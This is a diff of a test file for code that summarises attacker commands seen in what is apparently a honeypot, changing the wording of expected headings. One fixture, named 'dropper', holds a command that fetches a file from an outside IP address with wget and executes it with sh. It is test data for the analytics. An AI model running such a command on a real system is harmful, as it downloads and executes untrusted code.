@@ -56,7 +56,7 @@ describe("insideAnswer", () => {
   const dropper = { command: "wget http://203.0.113.5/a; sh a", total: "400000", tags: ["T1105", "T1059", "T1082"] };
   it("claims it only while most runs do nothing but ask", () => {
     const a = A.insideAnswer({ rows: [uname, { command: "echo ok", total: "29078", tags: [] }] });
-    expect(a).toMatchObject({ state: "ready", text: "Mostly they ask what kind of machine they have reached.", detail: "93% of the 391,457 times the 2 most common commands were run." });
+    expect(a).toMatchObject({ state: "ready", text: "Their most common commands ask what kind of machine they have reached.", detail: "93% of the 391,457 times the 2 most common commands were run." });
     expect(picked(a)[0].filter).toEqual({ kind: "technique", value: "T1082" });
   });
   it("describes the most common command otherwise", () => {
@@ -257,8 +257,8 @@ describe("the headings of the logins and the commands", () => {
     expect(A.commandHeading(null).state).toBe("missing");
   });
   it("counts the techniques that change something, out of all that were counted", () => {
-    expect(A.techniqueHeading(commands).text).toBe("Of 20,000 commands, 160 use a download program and 108 touch who can log in.");
-    expect(A.techniqueHeading({ allTotal: 20000, counts: { T1105: 1 } }).text).toBe("Of 20,000 commands, 1 uses a download program.");
+    expect(A.techniqueHeading(commands).text).toBe("Of the 20,000 most run commands, 160 use a download program and 108 touch who can log in.");
+    expect(A.techniqueHeading({ allTotal: 20000, counts: { T1105: 1 } }).text).toBe("Of the 20,000 most run commands, 1 uses a download program.");
     expect(A.techniqueHeading({ allTotal: 20000, counts: { T1105: 0 } }).state).toBe("changed");
     expect(A.techniqueHeading(undefined).state).toBe("missing");
   });
